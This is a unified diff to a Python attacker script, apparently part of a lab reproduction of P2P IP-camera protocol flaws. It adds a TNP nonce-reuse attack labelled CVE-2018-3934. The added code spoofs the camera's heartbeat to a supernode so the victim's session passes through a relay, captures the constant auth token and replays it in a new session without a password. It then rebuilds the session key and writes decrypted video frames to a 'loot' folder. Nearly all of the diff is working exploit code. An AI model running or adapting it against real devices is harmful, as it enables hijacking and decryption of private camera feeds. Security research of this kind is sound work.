@@ -23,6 +23,13 @@ The attacker spoofs the camera's heartbeat (MSG_DEV_LGN) to the supernode,
 which updates its routing table. The victim's next lookup resolves to the
 attacker's relay, which transparently proxies the session to the real camera
 while reading and TAMPERING with the feed in transit.
+
+TNP replay variant (--tnp): the research document's PRIMARY target (Yi
+Technology, CVE-2018-3934). The TNP camera adds authentication but reuses one
+fixed nonce, so its auth token is constant. The attacker captures that token
+from one observed session, then replays it in a fresh session to authenticate
+with no password and decrypt the feed. The patched camera's fresh-nonce,
+password-bound key defeats the replay.
 """
 
 import socket
@@ -111,6 +118,7 @@ def steal_feed(dev_addr, loot_dir):
         recv(sock)   # MSG_P2P_RDY
     except socket.timeout:
         print("[attacker]     no response to punch", flush=True)
+        sock.close()
         return False
 
     p.send(sock, p.pack(p.MSG_DRW, {"cmd": "stream_req"}))   # no password offered
@@ -142,6 +150,7 @@ def steal_feed(dev_addr, loot_dir):
                       f"({len(jpg)} bytes, opens as an image)", flush=True)
     except socket.timeout:
         pass
+    sock.close()
     return frames > 0
 
 
@@ -258,6 +267,127 @@ def mitm_relay(super_addr, target_uid, relay_host, relay_port, loot_dir):
     return frames > 0
 
 
+# --------------------------------------------------------------------------
+# Attack 4: TNP nonce-reuse auth bypass (Yi Technology, CVE-2018-3934).
+# The TNP camera reuses ONE fixed nonce every session, so its auth token is
+# constant and rides the wire in the clear. The attacker CAPTURES that token
+# from one observed session (here via an on-path relay), then in a FRESH,
+# independent session REPLAYS it: the camera accepts it with no password (the
+# bypass), and because the feed key is derived from that same wire token, the
+# attacker reconstructs the key and decrypts the stream.
+# --------------------------------------------------------------------------
+def tnp_attack(super_addr, target_uid, relay_host, relay_port, loot_dir):
+    scout = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    scout.settimeout(2.0)
+
+    p.send(scout, p.pack(p.MSG_P2P_REQ, {"uid": target_uid}), super_addr)
+    _, pl = p.unpack(recv(scout))
+    if not pl.get("found"):
+        print(f"[attacker/tnp] target {target_uid} not online", flush=True)
+        scout.close()
+        return False
+    real_cam = (pl["ip"], int(pl["port"]))
+
+    # Spoof the heartbeat so the victim's session is routed through our relay.
+    p.send(scout, p.pack(p.MSG_DEV_LGN, {"uid": target_uid, "port": relay_port}),
+           super_addr)
+    scout.recvfrom(65536)   # DEV_LGN_ACK
+    scout.close()
+    print(f"[attacker/tnp] located camera {real_cam[0]}:{real_cam[1]}, "
+          f"spoofed heartbeat -> on-path at {relay_host}:{relay_port}", flush=True)
+
+    relay = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    relay.bind((relay_host, relay_port))
+    relay.settimeout(8.0)
+    to_cam = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    to_cam.settimeout(3.0)
+
+    captured_token = None
+    try:
+        # Transparently relay one legit session, reading the token in transit.
+        data, victim = relay.recvfrom(65536)          # victim punch
+        p.send(to_cam, data, real_cam)
+        to_cam.recvfrom(65536)                        # P2P_RDY
+        p.send(relay, p.pack(p.MSG_P2P_RDY, {"uid": target_uid}), victim)
+
+        data, _ = relay.recvfrom(65536)               # auth_init
+        p.send(to_cam, data, real_cam)
+        resp, _ = to_cam.recvfrom(65536)              # challenge
+        p.send(relay, resp, victim)
+
+        data, _ = relay.recvfrom(65536)               # auth_resp (carries the token)
+        _, vpl = p.unpack(data)
+        captured_token = vpl.get("token")
+        print(f"[attacker/tnp] captured auth token on the wire: "
+              f"{captured_token}", flush=True)
+        p.send(to_cam, data, real_cam)
+        resp, _ = to_cam.recvfrom(65536)              # auth_ok
+        p.send(relay, resp, victim)
+
+        data, _ = relay.recvfrom(65536)               # stream_req
+        p.send(to_cam, data, real_cam)
+        while True:                                   # relay the pushed feed on
+            frame, _ = to_cam.recvfrom(65536)
+            p.send(relay, frame, victim)
+    except socket.timeout:
+        pass
+    relay.close()
+    to_cam.close()
+
+    if not captured_token:
+        print("[attacker/tnp] no token observed", flush=True)
+        return False
+
+    return _tnp_replay(real_cam, captured_token, loot_dir)
+
+
+def _tnp_replay(dev_addr, token, loot_dir):
+    """Fresh session, no password: replay the captured token and decrypt."""
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    sock.connect(dev_addr)
+    sock.settimeout(2.0)
+    os.makedirs(loot_dir, exist_ok=True)
+
+    p.send(sock, p.pack(p.MSG_PUNCH_PKT, {}))
+    try:
+        recv(sock)   # P2P_RDY
+    except socket.timeout:
+        print("[attacker/tnp]     no response to punch", flush=True)
+        sock.close()
+        return False
+
+    p.send(sock, p.pack(p.MSG_DRW, {"cmd": "auth_init"}))
+    _, pl = p.unpack(recv(sock))
+    nonce = bytes.fromhex(pl["nonce"])
+    p.send(sock, p.pack(p.MSG_DRW, {"cmd": "auth_resp", "token": token}))  # REPLAY
+    _, pl = p.unpack(recv(sock))
+    if pl.get("cmd") != "auth_ok":
+        print("[attacker/tnp]     replay REJECTED (fresh nonce) - blocked", flush=True)
+        sock.close()
+        return False
+    print("[attacker/tnp]     authenticated by REPLAY with NO password "
+          "(reused nonce) - CVE-2018-3934 bypass", flush=True)
+    skey = p.tnp_session_key(token, nonce)   # key reconstructed from wire values
+
+    p.send(sock, p.pack(p.MSG_DRW, {"cmd": "stream_req"}))
+    frames = 0
+    try:
+        while True:
+            _, pl = p.unpack(recv(sock))
+            if pl.get("cmd") == "frame":
+                frames += 1
+                jpg = p.stream_xor(skey, pl["ctr"], bytes.fromhex(pl["ct"]))
+                path = os.path.join(loot_dir, f"tnp_frame_{pl['n']:02d}.jpg")
+                with open(path, "wb") as f:
+                    f.write(jpg)
+                print(f"[attacker/tnp]     decrypted frame {pl['n']} -> {path} "
+                      f"({len(jpg)} bytes, opens as an image)", flush=True)
+    except socket.timeout:
+        pass
+    sock.close()
+    return frames > 0
+
+
 def run(super_host, super_port, prefix, start, count):
     super_addr = (super_host, super_port)
     print("[attacker] enumerating predictable UIDs via the supernode "
@@ -291,11 +421,18 @@ if __name__ == "__main__":
     ap.add_argument("--mitm", action="store_true", help="MITM via heartbeat spoofing")
     ap.add_argument("--mitm-uid", default="", help="target UID to hijack")
     ap.add_argument("--mitm-relay-port", type=int, default=40099)
+    ap.add_argument("--tnp", action="store_true", help="TNP replay bypass (CVE-2018-3934)")
+    ap.add_argument("--tnp-uid", default="", help="target TNP UID")
     args = ap.parse_args()
     if args.mitm:
         loot = os.path.join(os.path.dirname(os.path.abspath(__file__)),
                             "mitm_loot")
         mitm_relay((args.super_host, args.super_port), args.mitm_uid,
+                   args.super_host, args.mitm_relay_port, loot)
+    elif args.tnp:
+        loot = os.path.join(os.path.dirname(os.path.abspath(__file__)),
+                            "tnp_loot")
+        tnp_attack((args.super_host, args.super_port), args.tnp_uid,
                    args.super_host, args.mitm_relay_port, loot)
     else:
         run(args.super_host, args.super_port, args.prefix, args.start, args.count)
